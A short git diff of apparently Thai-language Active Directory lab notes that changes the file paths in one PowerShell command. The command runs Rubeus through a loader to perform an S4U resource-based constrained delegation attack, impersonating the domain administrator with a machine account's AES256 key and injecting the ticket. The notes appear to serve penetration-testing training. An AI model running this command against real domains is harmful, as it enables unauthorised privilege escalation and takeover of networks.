@@ -34,7 +34,7 @@ Get-DomainRBCD -Identity mgmtsrv.tech.corp
 ```
 
 ```powershell
-C:\AD\Tools\Loader.exe -path C:\AD\Tools\Rubeus.exe -args s4u /user:dcorp-std668$ /aes256:2d5c8ee75eaecd9efc4f0008cbb3302eec4f5b6494940e439553b9b02621c913  /msdsspn:http/dcorp-mgmt /impersonateuser:administrator /ptt
+.\Loader.exe -path .\Rubeus.exe -args s4u /user:dcorp-std668$ /aes256:2d5c8ee75eaecd9efc4f0008cbb3302eec4f5b6494940e439553b9b02621c913  /msdsspn:http/dcorp-mgmt /impersonateuser:administrator /ptt
 ```
 
 ## ✅ ผลลัพธ์ที่ได้ (What You Get)
